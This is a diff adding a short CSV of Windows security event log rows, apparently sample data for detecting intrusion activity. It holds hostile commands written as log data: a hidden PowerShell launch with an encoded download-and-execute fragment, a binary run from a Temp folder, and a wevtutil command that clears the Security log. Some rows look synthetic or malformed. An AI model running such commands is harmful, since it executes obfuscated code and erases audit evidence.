@@ -1,0 +1,6 @@
+TimeCreated,Computer,SubjectUserName,EventID,ObjectName,CommandLine,SourceIp
+2026-12-12T02:14:03Z,WIN10-01,CORP\alice,4624,C:\Windows\System32\lsass.exe,,10.20.30.40
+2026-12-12T02:14:41Z,WIN10-01,CORP\alice,4688,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA,10.20.30.40
+2026-12-12T02:15:12Z,WIN10-01,CORP\alice,4688,C:\Users\alice\AppData\Local\Temp\svc.exe,,10.20.30.40
+2026-12-12T02:16:55Z,WIN10-01,CORP\alice,1102,wevtutil.exe,wevtutil.exe cl Security,
+2026-12-12T02:18:20Z,DC-01,CORP\svc-deploy,4768,,\,
